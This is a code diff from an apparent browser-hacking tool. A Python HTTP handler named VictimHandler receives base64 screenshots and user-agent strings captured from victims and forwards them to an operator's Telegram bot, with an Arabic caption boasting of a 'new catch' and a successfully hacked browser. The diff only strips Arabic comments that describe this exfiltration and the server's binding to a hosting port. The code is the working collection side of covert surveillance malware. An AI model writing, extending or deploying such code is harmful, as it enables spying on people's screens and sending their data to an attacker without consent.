@@ -76,12 +76,10 @@ class VictimHandler(BaseHTTPRequestHandler):
                 img_data = data['image'].split(',')[1]
                 user_agent = data['info']
                 
-                # تحويل الصورة إلى ذاكرة مؤقتة بدلاً من حفظها كملف
                 img_bytes = base64.b64decode(img_data)
                 photo = io.BytesIO(img_bytes)
                 photo.name = 'victim_screen.png'
                 
-                # تمرير لقطة شاشة الضحية مباشرة إلى بوت التيليجرام
                 bot.send_photo(ADMIN_ID, photo, caption=f"📸 **صيد جديد! تم اختراق متصفح الضحية بنجاح 🩸**\n\n`{user_agent}`", parse_mode="Markdown")
                 
             except Exception as e:
@@ -91,7 +89,6 @@ class VictimHandler(BaseHTTPRequestHandler):
             self.end_headers()
 
 def run_server():
-    # سحب المنفذ الديناميكي من ريندر والربط على 0.0.0.0
     port = int(os.environ.get("PORT", 10000))
     server_address = ('0.0.0.0', port)
     httpd = HTTPServer(server_address, VictimHandler)
